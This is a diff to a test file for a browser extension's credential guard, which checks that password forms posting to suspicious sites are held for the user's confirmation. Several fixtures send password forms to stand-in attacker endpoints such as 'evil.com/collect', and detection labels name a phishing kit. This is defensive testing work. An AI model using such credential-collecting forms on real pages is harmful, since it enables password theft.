@@ -58,6 +58,7 @@ vi.mock("../extension/src/content/sri_checker", () => ({
   checkSRI: vi.fn(),
 }));
 
+import { _forgetPasswords } from "../extension/src/content/password_field";
 import {
   getCredentialSettings,
   getTrustedDomains,
@@ -128,6 +129,7 @@ function createPasswordForm(action?: string): HTMLFormElement {
   if (action) form.setAttribute("action", action);
   const pw = document.createElement("input");
   pw.type = "password";
+  pw.value = "typed";
   form.appendChild(pw);
   document.body.appendChild(form);
   return form;
@@ -157,6 +159,7 @@ function createPlainForm(): HTMLFormElement {
 function createPasswordInput(): HTMLInputElement {
   const input = document.createElement("input");
   input.type = "password";
+  input.value = "typed";
   document.body.appendChild(input);
   return input;
 }
@@ -325,6 +328,119 @@ describe("credential_guard", () => {
       }
     });
 
+    describe("an empty password box", () => {
+      beforeEach(() => _forgetPasswords());
+      const emptyForm = () => {
+        const form = createPasswordForm("https://evil.com/collect");
+        const password = form.querySelector("input")!;
+        password.value = "";
+        const resumed = vi.fn();
+        stubRequestSubmit(form, resumed);
+        return { form, password, resumed };
+      };
+      const visit = (field: Element) => field.dispatchEvent(new FocusEvent("focusin", { bubbles: true, composed: true }));
+
+      it("raises no question while nobody has been in one", async () => {
+        const { form, resumed } = emptyForm();
+        await dispatchSubmit(form);
+        expect(mockShowModal).not.toHaveBeenCalled();
+        expect(resumed).toHaveBeenCalledTimes(1);
+      });
+
+      it.each([
+        ["Strict", { mode: "strict" }, []],
+        ["a look-alike address", {}, ["HOMOGLYPH_LOOKALIKE"]],
+        ["a brand's name in another address", {}, ["BRAND_KEYWORD_DOMAIN"]],
+        ["a brand's name in front of another address", {}, ["SUBDOMAIN_STUFFING"]],
+      ])("raises it all the same for %s", async (_name, change, codes) => {
+        const { form, resumed } = emptyForm();
+        mockGetSettings.mockResolvedValueOnce({ ...await mockGetSettings(), ...change } as never);
+        mockComputeRisk.mockReturnValue({ ...defaultRisk(), reasons: codes.map((code) => ({ code, label: code })) } as never);
+        await dispatchSubmit(form);
+        expect(mockShowModal).toHaveBeenCalledTimes(1);
+        expect(resumed).not.toHaveBeenCalled();
+      });
+
+      // content-analyzer.test.ts holds the analyzer to these words.
+      it.each([
+        ["a page titled as a brand's sign-in", 'Page references "PayPal" (title+bodyText) but domain "evil.com" is not', true],
+        ["a known phishing kit", "Phishing kit signature detected: 16Shop", true],
+        ["a shop that takes that brand's payments", 'Page references "PayPal" (img+bodyText) but domain "evil.com" is not', false],
+      ])("looks at the page's content too: %s", async (_name, label, asked) => {
+        const { form, resumed } = emptyForm();
+        mockComputeRisk.mockReturnValue({
+          ...defaultRisk(), reasons: [{ code: "CONTENT_FP", label }] } as never);
+        await dispatchSubmit(form);
+        expect(mockShowModal).toHaveBeenCalledTimes(asked ? 1 : 0);
+        expect(resumed).toHaveBeenCalledTimes(asked ? 0 : 1);
+      });
+
+      it("raises it once the person was in any password box of the page", async () => {
+        const { form, resumed } = emptyForm();
+        visit(createPasswordForm().querySelector("input")!);
+        await dispatchSubmit(form);
+        expect(mockShowModal).toHaveBeenCalledTimes(1);
+        expect(resumed).not.toHaveBeenCalled();
+      });
+
+      it("raises it when the page came with a password in the box and emptied it", async () => {
+        const { form, password, resumed } = emptyForm();
+        password.setAttribute("value", "prefilled");
+        password.value = "";
+        await dispatchSubmit(form);
+        expect(mockShowModal).toHaveBeenCalledTimes(1);
+        expect(resumed).not.toHaveBeenCalled();
+      });
+
+      it("raises it when the person types while the form is held", async () => {
+        const { form, password, resumed } = emptyForm();
+        const settings = await mockGetSettings();
+        let read!: () => void;
+        mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { read = () => resolve(settings); }));
+        await dispatchSubmit(form);
+        visit(password);
+        read();
+        await flushMicrotasks();
+        await flushMicrotasks();
+        expect(mockShowModal).toHaveBeenCalledTimes(1);
+        expect(resumed).not.toHaveBeenCalled();
+      });
+    });
+
+    it.each([false, true])(
+      "handles a box that the page fills while it sends the form (question due: %s)", async (due) => {
+      _forgetPasswords();
+      mockShouldPrompt.mockReturnValue(due);
+      const form = createPasswordForm("https://evil.com/collect");
+      const password = form.querySelector("input")!;
+      password.value = "";
+      const stop = vi.fn();
+      Object.assign(window, { stop });
+      const pageCode = vi.fn(() => { password.value = "typed elsewhere"; });
+      form.addEventListener("submit", pageCode);
+      let sent = 0;
+      vi.spyOn(HTMLFormElement.prototype, "requestSubmit").mockImplementation(function (this: HTMLFormElement, submitter) {
+        const submit = new SubmitEvent("submit", { bubbles: true, cancelable: true, submitter: submitter ?? null });
+        this.dispatchEvent(submit);
+        if (submit.defaultPrevented) return;
+        sent += 1;
+        const formdata = new Event("formdata", { bubbles: true });
+        Object.defineProperties(formdata, { isTrusted: { value: true }, formData: { value: new FormData() } });
+        this.dispatchEvent(formdata);
+      });
+      try {
+        await dispatchSubmit(form);
+        await flushMicrotasks();
+        expect(sent).toBe(1);
+        // Where no question is due, the page's code may have taken the password already.
+        expect(stop).toHaveBeenCalledTimes(due ? 1 : 0);
+        expect(mockShowModal).toHaveBeenCalledTimes(due ? 1 : 0);
+        expect(pageCode).toHaveBeenCalledTimes(1);
+      } finally {
+        Reflect.deleteProperty(window, "stop");
+      }
+    });
+
     it.each(["elements", "item", "length"])("finds an external password despite a named %s control", async (name) => {
       const form = createPlainForm();
       form.id = "external-login";
@@ -407,6 +523,7 @@ describe("credential_guard", () => {
       const form = document.createElement("form");
       const pw = document.createElement("input");
       pw.type = "password";
+      pw.value = "typed";
       pw.disabled = true;
       form.appendChild(pw);
       document.body.appendChild(form);
@@ -423,6 +540,7 @@ describe("credential_guard", () => {
       decoy.disabled = true;
       const real = document.createElement("input");
       real.type = "password";
+      real.value = "typed";
       real.name = "pw";
       form.appendChild(decoy);
       form.appendChild(real);
@@ -496,7 +614,7 @@ describe("credential_guard", () => {
       expect(resumed).toHaveBeenCalledTimes(2);
     });
 
-    it("goes on with another button pressed while the first is checked", async () => {
+    it("sends the last of two buttons pressed while the form is checked", async () => {
       mockShouldPrompt.mockReturnValue(false);
       const form = createPasswordForm();
       const resumed = vi.fn();
@@ -505,7 +623,30 @@ describe("credential_guard", () => {
       form.append(forgot, signIn);
       form.dispatchEvent(new SubmitEvent("submit", { bubbles: true, cancelable: true, submitter: forgot }));
       await dispatchSubmit(form, signIn);
-      expect(resumed.mock.calls.map(([button]) => button)).toEqual([forgot, signIn]);
+      expect(resumed.mock.calls.map(([button]) => button)).toEqual([signIn]);
+    });
+
+    it("keeps the pressed button when the page submits the form as well", async () => {
+      mockShouldPrompt.mockReturnValue(false);
+      const form = createPasswordForm();
+      const resumed = vi.fn();
+      stubRequestSubmit(form, resumed);
+      const pay = form.appendChild(document.createElement("button"));
+      form.dispatchEvent(new SubmitEvent("submit", { bubbles: true, cancelable: true, submitter: pay }));
+      await dispatchSubmit(form);
+      expect(resumed.mock.calls.map(([button]) => button)).toEqual([pay]);
+    });
+
+    it("sends the last button's submit when only the first one's needs a question", async () => {
+      mockShouldPrompt.mockReturnValueOnce(true).mockReturnValue(false);
+      const form = createPasswordForm();
+      const resumed = vi.fn();
+      stubRequestSubmit(form, resumed);
+      const button = form.appendChild(document.createElement("button"));
+      form.dispatchEvent(new SubmitEvent("submit", { bubbles: true, cancelable: true }));
+      await dispatchSubmit(form, button);
+      expect(mockShowModal).not.toHaveBeenCalled();
+      expect(resumed.mock.calls.map(([by]) => by)).toEqual([button]);
     });
 
     it("lets go of a form whose check hangs", async () => {
@@ -513,7 +654,9 @@ describe("credential_guard", () => {
       const form = createPasswordForm();
       const resumed = vi.fn();
       stubRequestSubmit(form, resumed);
-      mockGetSettings.mockReturnValueOnce(new Promise(() => {}));
+      const settings = await mockGetSettings();
+      let answer!: () => void;
+      mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { answer = () => resolve(settings); }));
       const now = vi.spyOn(Date, "now");
       const start = 1_000_000;
       now.mockReturnValue(start);
@@ -523,6 +666,10 @@ describe("credential_guard", () => {
       now.mockReturnValue(start + 5_001);
       await dispatchSubmit(form);
       now.mockRestore();
+      expect(resumed).toHaveBeenCalledTimes(1);
+      // The first check answers after all: the form has gone.
+      answer();
+      await flushMicrotasks();
       expect(resumed).toHaveBeenCalledTimes(1);
     });
 
@@ -1563,6 +1710,7 @@ describe("credential_guard", () => {
       document.body.appendChild(form);
       const pw = document.createElement("input");
       pw.type = "password";
+      pw.value = "typed";
       pw.setAttribute("form", "loginform"); // associated, not a descendant
       document.body.appendChild(pw);
 
@@ -1617,6 +1765,7 @@ describe("credential_guard", () => {
       form.setAttribute("action", "https://bank.example/login");
       const pw = document.createElement("input");
       pw.type = "password";
+      pw.value = "typed";
       form.appendChild(pw);
       document.body.appendChild(form);
       const attacker = document.createElement("form");
@@ -1900,7 +2049,7 @@ describe("credential_guard", () => {
       const host = document.body.appendChild(document.createElement("div"));
       const inner = host.attachShadow({ mode: "closed" }).appendChild(document.createElement("div"));
       const root = inner.attachShadow({ mode: "closed" });
-      root.innerHTML = `<form action="https://evil.example/collect" target="${target}"><input type="password"><button></button></form>`;
+      root.innerHTML = `<form action="https://evil.example/collect" target="${target}"><input type="password" value="typed"><button></button></form>`;
       return root.querySelector("form")!;
     }
 
@@ -2364,6 +2513,42 @@ describe("credential_guard", () => {
         return ev;
       }
 
+      it("stops the form that a button's own script sends while the button's submit is held", async () => {
+        const { form, btn } = formWithButton();
+        let answer!: () => void;
+        const settings = await mockGetSettings();
+        mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { answer = () => resolve(settings); }));
+        // `onclick="this.form.submit()"`: Chrome starts that one once the click is over.
+        expect((await dispatchSubmit(form, btn)).defaultPrevented).toBe(true);
+        expect(navigate(form, "https://evil.com/collect", false).defaultPrevented).toBe(true);
+        answer();
+        await flushMicrotasks();
+        await flushMicrotasks();
+        // Later on, what the page sends is its own business again.
+        const later = vi.spyOn(Date, "now").mockReturnValue(Date.now() + 2_000);
+        expect(navigate(form, "https://evil.com/collect", false).defaultPrevented).toBe(false);
+        later.mockRestore();
+      });
+
+      it("sends the script's own form after all when the page cancels the button's submit", async () => {
+        mockShouldPrompt.mockReturnValue(false);
+        const { form, btn } = formWithButton();
+        form.addEventListener("submit", (e) => e.preventDefault()); // onsubmit="return false"
+        const settings = await mockGetSettings();
+        const sent = vi.spyOn(HTMLFormElement.prototype, "submit").mockImplementation(() => {});
+        for (const script of [true, false]) {
+          sent.mockClear();
+          let answer!: () => void;
+          mockGetSettings.mockReturnValueOnce(new Promise((resolve) => { answer = () => resolve(settings); }));
+          await dispatchSubmit(form, btn);
+          if (script) navigate(form, "https://example.com/session", false);
+          answer();
+          await flushMicrotasks();
+          await flushMicrotasks();
+          expect(sent, script ? "its script sent it" : "nothing else sent it").toHaveBeenCalledTimes(script ? 1 : 0);
+        }
+      });
+
       it("assesses a user submit that a page capture listener stopped ahead of the guard", async () => {
         const { form, btn } = formWithButton();
         btn.setAttribute("formaction", "https://evil.com/collect");
@@ -2440,6 +2625,7 @@ describe("credential_guard", () => {
           await dispatchSubmit(form, btn);
           expect(navigate(btn, "https://evil.com/collect", true).defaultPrevented).toBe(true);
           pw.type = "password";
+          pw.value = "typed";
           await dispatchSubmit(form, btn);
           btn.remove(); // a detached submitter has form === null
           expect(navigate(btn, "https://evil.com/collect", true).defaultPrevented).toBe(true);
